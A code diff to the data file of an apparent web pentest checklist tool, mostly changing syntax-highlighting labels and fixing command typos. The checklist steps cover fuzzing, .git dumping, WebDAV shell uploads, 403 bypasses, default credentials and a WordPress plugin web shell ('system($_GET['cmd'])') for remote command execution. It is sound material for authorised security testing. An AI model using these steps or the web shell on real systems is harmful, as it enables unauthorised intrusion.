@@ -32,7 +32,7 @@ checklist["web_pentest_general"] = [
                 description: "Source and comments: credentials, users, hidden paths, hosts, versions.",
                 code: `# 1. Read the source/comments of every page: creds, users, paths, versions
 Utilize the 'comment extractor' feature within this plugin`,
-                code_language: bash,
+                code_language: synt_bash,
             },
             {
                 title: "CMS scanners (wpscan, joomscan, CMSmap)",
@@ -42,7 +42,7 @@ Utilize the 'comment extractor' feature within this plugin`,
 # WordPress: wpscan - https://github.com/wpscanteam/wpscan (full command in chapter 5)
 # Joomla: joomscan - https://github.com/OWASP/joomscan
 # WordPress, Joomla, Drupal, Moodle: CMSmap - https://github.com/dionach/CMSmap`,
-                code_language: bash,
+                code_language: synt_bash,
             },
         ]
     },
@@ -56,7 +56,7 @@ Utilize the 'comment extractor' feature within this plugin`,
 katana -u http://{{RHOST}} -headless -no-incognito | tee katana_output.txt
 
 # Note: check the output for endpoints, parameters and JS files`,
-                code_language: bash,
+                code_language: synt_bash,
             },
             {
                 title: "Directory & file fuzzing (feroxbuster)",
@@ -81,7 +81,7 @@ feroxbuster -u http://{{RHOST}} -t 10 -w /usr/share/wordlists/seclists/Discovery
 # --add-slash : appends a slash
 # --rate-limit 5 : limit requests to 5 per second (combine with -t)
 # -H "Cookie: KEY=VALUE" : scan as a logged-in user`,
-                code_language: "language-bash",
+                code_language: synt_bash,
             },
             {
                 title: "Virtual host fuzzing (ffuf)",
@@ -95,13 +95,13 @@ ffuf -w /usr/share/wordlists/seclists/Discovery/DNS/subdomains-top1million-11000
 # Useful options:
 # -fs : filter responses on size
 # -fw : filter responses on word count`,
-                code_language: "language-bash",
+                code_language: synt_bash,
             },
             {
                 title: "Parameter fuzzing (ffuf)",
                 description: "Fuzz GET parameter names with ffuf to find hidden parameters on a page or endpoint.",
                 code: `# 1. Fuzz GET parameter names (point -u at a specific page)
-ffuf -w /usr/share/seclists/Discovery/Web-Content/burp-parameter-names.txt -u http://{{RHOST}}/?FUZZ=id
+ffuf -w /usr/share/wordlists/seclists/Discovery/Web-Content/burp-parameter-names.txt -u http://{{RHOST}}/?FUZZ=id
 
 # Note: filter the default with -fs/-fw; other sizes = parameter used
 
@@ -109,7 +109,7 @@ ffuf -w /usr/share/seclists/Discovery/Web-Content/burp-parameter-names.txt -u ht
 # -fs : filter responses on size
 # -fw : filter responses on word count
 # -H "key: value" : add header(s), e.g. a session cookie`,
-                code_language: "#",
+                code_language: synt_bash,
             },
             {
                 title: "Exposed .git directory (git-dumper)",
@@ -133,7 +133,7 @@ git log -p > git_commit_history.txt # log the output of all commits to a textfil
 git branch -a # show all branches
 git checkout [branch name] # checkout the branch and check the files for any sensitive information
 `,
-                code_language: bash,
+                code_language: synt_bash,
             },
             {
                 title: "WebDAV checks",
@@ -170,7 +170,7 @@ curl -X PROPFIND http://target.com/webdav/ -u admin:admin
 
 # Note: PUT allowed? Upload a shell (blocked? upload .txt, MOVE to .php/.aspx)
 `,
-                code_language: bash,
+                code_language: synt_bash,
             },
         ]
     },
@@ -193,7 +193,7 @@ curl -X PROPFIND http://target.com/webdav/ -u admin:admin
 # - etc.
 # 2. Confirm: '' should restore it; then manual payloads or sqlmap`,
 
-                code_language: bash,
+                code_language: synt_bash,
             },
             {
                 title: "Mass assignment",
@@ -235,7 +235,7 @@ _method=patch&authenticity_token=uSUVZh6NUAqbJaLnpURJ_QO1vMvLDZsrb3HggiJDM67WuCn
     "updated_at": "2025-10-27T17:46:57.202Z"
 }
 `,
-                code_language: bash,
+                code_language: synt_bash,
             },
         ]
     },
@@ -263,23 +263,23 @@ root:no pass
 # e.g. wordpress:wordpress, joomla:joomla, nexus:nexus
 
 # 3. Look up the documented default credentials of the product`,
-                code_language: bash,
+                code_language: synt_bash,
             },
             {
                 title: "403-bypass",
                 description: "Bypass a 403 with header, path and method tricks (4-ZERO-3).",
                 code: `# 1. Run the header-based bypass techniques against the forbidden path (replace /logs). Reference: https://github.com/0xrisec/4-ZERO-3/
-403-bypass.sh -u http://{{RHOST}}/logs --header | tee 403_bypass_output.txt
+403-bypass.sh -u http://{{RHOST}}/logs --header | tee 403_bypass_header.txt
 
 # 2. If that fails, run all known techniques
-403-bypass.sh -u http://{{RHOST}}/logs --exploit | tee 403_bypass_output.txt
+403-bypass.sh -u http://{{RHOST}}/logs --exploit | tee 403_bypass_exploit.txt
 
 # 3. Look for a different status code or length than the 403
 - filter on status, e.g.: 400, 200, 403, 404
 - then filter on length, e.g.:
-cat 403_bypass_output.txt | grep "404" | cut -d "," -f 2 | cut -d ":" -f 2 | sort
+cat 403_bypass_header.txt 403_bypass_exploit.txt | grep "404" | cut -d "," -f 2 | cut -d ":" -f 2 | sort
 `,
-                code_language: bash,
+                code_language: synt_bash,
             },
         ]
     },
@@ -291,7 +291,7 @@ cat 403_bypass_output.txt | grep "404" | cut -d "," -f 2 | cut -d ":" -f 2 | sor
                 description: "Enumerate WordPress with wpscan and check versions, plugins, users, interesting files and directory listing.",
                 code: `# 1. Version, plugins, themes, backups, DB exports, users and media
 # Note: add --api-token <token> (free) to list known vulnerabilities
-wpscan -e ap,at,cb,dbe,u,m --url {{RHOST}} | tee wpscan_output_all.txt
+wpscan -e ap,at,cb,dbe,u,m --url http://{{RHOST}} | tee wpscan_output_all.txt
 
 # 2. Look up known vulnerabilities for the versions found
 - Check themes for vulnerabilities
@@ -316,7 +316,7 @@ wpscan -e ap,at,cb,dbe,u,m --url {{RHOST}} | tee wpscan_output_all.txt
   - /wp-content/plugins/
   - /wp-content/themes/
   - /wp-content/uploads/`,
-                code_language: bash,
+                code_language: synt_bash,
             },
             {
                 title: "WordPress - uninstalled instance",
@@ -352,7 +352,7 @@ services:
       timeout: 5s
       retries: 10
       start_period: 30s`,
-                code_language: "language-markdown",
+                code_language: synt_markdown,
             },
             {
                 title: "WordPress - malicious plugin (RCE)",
@@ -377,14 +377,14 @@ system($_GET['cmd']);
 ### --- END PLUGIN CODE --- ###
 
 # 2. Zip the plugin
-zip - r shell.zip shell.php
+zip -r shell.zip shell.php
 
 # 3. Upload the zip via Plugins > Add New > Upload Plugin (http://{{RHOST}}/wp-admin/plugin-install.php) and activate it
 ...
 
 # 4. Execute commands through the plugin URL
 http://{{RHOST}}/wp-content/plugins/shell/shell.php?cmd=id`,
-                code_language: bash,
+                code_language: synt_bash,
             },
         ]
     }
